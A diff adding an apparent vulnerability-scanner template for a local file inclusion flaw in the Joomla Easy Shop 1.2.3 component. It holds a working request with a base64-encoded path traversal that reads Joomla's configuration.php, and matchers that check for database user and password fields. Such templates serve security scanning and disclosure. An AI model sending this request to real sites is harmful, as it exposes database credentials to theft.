@@ -1,0 +1,21 @@
+id: joomla-easyshop-lfi
+info:
+  name: Joomla! Component Easy Shop 1.2.3 - Local File Inclusion
+  severity: high
+  tags:
+  - cnvd
+  - cnvd2023
+  - file-upload
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/index.php?option=com_easyshop&task=ajax.loadImage&file=Li4vLi4vY29uZmlndXJhdGlvbi5waHA='
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains_all(body, "<?php", "class JConfig {")
+    - contains_any(body, "$user", "$password", "$dbtype")
+    - status_code == 200
+    condition: and
